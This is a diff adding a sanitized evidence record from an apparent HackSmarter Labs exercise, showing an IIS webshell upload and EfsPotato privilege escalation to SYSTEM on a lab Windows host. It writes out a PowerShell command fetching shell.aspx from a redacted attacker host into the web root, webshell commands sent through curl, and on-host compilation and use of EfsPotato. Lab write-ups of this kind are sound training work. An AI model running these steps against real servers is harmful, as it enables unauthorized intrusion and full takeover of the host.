@@ -1,0 +1,55 @@
+Evasive (HackSmarter Labs) — Redacted Evidence: IIS Webshell and EfsPotato
+===========================================================================
+
+Host: 10.0.17.193 (winserver01.hs)
+Source: lab console transcript, sanitized for public release.
+
+Webshell upload and identity check
+----------------------------------
+From the alfonso shell, an ASPX command webshell was downloaded to the IIS
+web root (webshell source not published; attacker server redacted):
+
+C:\Windows\Tasks\mail> powershell -NoP -ExecutionPolicy Bypass -Command \
+    "Invoke-WebRequest http://<ATTACKER_IP>:8080/shell.aspx -OutFile C:\inetpub\wwwroot\shell.aspx"
+
+$ curl 'http://10.0.17.193/shell.aspx?c=whoami'
+iis apppool\defaultapppool
+
+$ curl 'http://10.0.17.193/shell.aspx?c=whoami%20/priv'
+PRIVILEGES INFORMATION
+----------------------
+Privilege Name                Description                               State
+============================= ========================================= ========
+SeAssignPrimaryTokenPrivilege Replace a process level token             Disabled
+SeIncreaseQuotaPrivilege      Adjust memory quotas for a process        Disabled
+...
+SeImpersonatePrivilege        Impersonate a client after authentication Enabled
+...
+
+EfsPotato compilation and SYSTEM escalation
+-------------------------------------------
+EfsPotato.cs was placed in C:\Windows\Temp and compiled on the host with
+the built-in .NET Framework C# compiler:
+
+C:\Windows\Microsoft.NET\Framework\v4.0.30319\csc.exe /nologo
+  /out:C:\Windows\Temp\EfsPotato.exe C:\Windows\Temp\EfsPotato.cs
+  -nowarn:1691,618
+
+$ curl ... "c=C:\Windows\Temp\EfsPotato.exe whoami"
+Exploit for EfsPotato(MS-EFSR EfsRpcEncryptFileSrv with SeImpersonatePrivilege local privalege escalation vulnerability).
+[+] Current user: IIS APPPOOL\DefaultAppPool
+[+] Pipe: \pipe\lsarpc
+[!] binding ok (handle=c18390)
+[+] Get Token: 888
+[!] process with pid: 5308 created.
+==============================
+nt authority\system
+
+Notes
+-----
+- IIS runs the uploaded ASPX request under iis apppool\defaultapppool with
+  SeImpersonatePrivilege enabled, the precondition for EfsPotato.
+- EfsPotato elevates the impersonated token to nt authority\system.
+- The webshell source and live shell URL are not published; the path is
+  described for reproduction in an authorized lab only.
+- The attacker web server address is redacted as <ATTACKER_IP>.
